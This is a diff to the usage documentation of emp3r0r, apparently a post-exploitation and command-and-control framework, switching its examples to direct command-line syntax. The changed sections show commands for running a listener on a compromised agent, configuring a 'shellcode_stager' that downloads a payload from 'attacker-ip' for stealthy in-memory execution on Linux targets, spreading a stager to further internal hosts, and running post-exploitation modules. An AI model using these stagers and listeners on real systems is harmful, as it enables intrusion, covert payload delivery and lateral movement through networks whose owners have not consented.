@@ -106,20 +106,14 @@ The listener module runs on compromised agents within the target network:
 
 **Example Usage:**
 
-From the emp3r0r console:
+From the emp3r0r console, run the module directly by its literal name:
 
 ```bash
 # Select the compromised agent
 target <agent_id>
 
-# Configure and run listener module
-use listener
-set payload /tmp/agent              # Path to agent binary on compromised host
-set listener http_aes_compressed    # or tcp_aes_compressed, udp_aes_compressed
-set port 8080
-set compression on
-set passphrase my_secret_key
-run
+# Run listener module directly
+listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
 ```
 
 ## 4. Recommended Stealth Deployment: shellcode_stager
@@ -128,10 +122,7 @@ For Linux targets, the **`shellcode_stager`** via memory execution is the gold s
 
 1.  **Preparation**: In the console, configure the `shellcode_stager`:
     ```bash
-    use shellcode_stager
-    set DOWNLOAD_HOST attacker-ip
-    set DOWNLOAD_PORT 8080
-    run
+    shellcode_stager --DOWNLOAD_HOST attacker-ip --DOWNLOAD_PORT 8080
     ```
 2.  **Listener Setup**: Ensure a matching standalone listener is running (e.g., `emp3r0r-listener --type http --port 8080`).
 3.  **Deployment**: Transfer the stager (executable or `.so`) to the target.
@@ -164,14 +155,7 @@ For internal network propagation:
 
 ```bash
 # From emp3r0r console
-use stager
-set DOWNLOAD_HOST <compromised-host-ip>
-set DOWNLOAD_PORT 8080
-set DOWNLOAD_PATH /
-set DOWNLOAD_KEY my_secret_key
-# Match the listener type configured on the agent
-set LISTENER_TYPE http  # or tcp, udp
-run
+stager --DOWNLOAD_HOST <compromised-host-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --LISTENER_TYPE http
 ```
 
 3. Deploy the stager to additional internal targets, which will download from the compromised host
@@ -192,20 +176,14 @@ target <agent_tag>
 
 ## 7. Post-Exploitation
 
-After selecting an agent, you can use various modules to perform tasks.
+After selecting an agent, you can use modules directly by their literal names.
 
 ```bash
-# List available modules
+# List available module commands
 ls_modules
 
-# Use a module
-use <module_name>
-
-# Set module options
-set <option> <value>
-
-# Run the module
-run
+# Run a module directly
+listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
 ```
 
 - **In-Memory Helpers**:
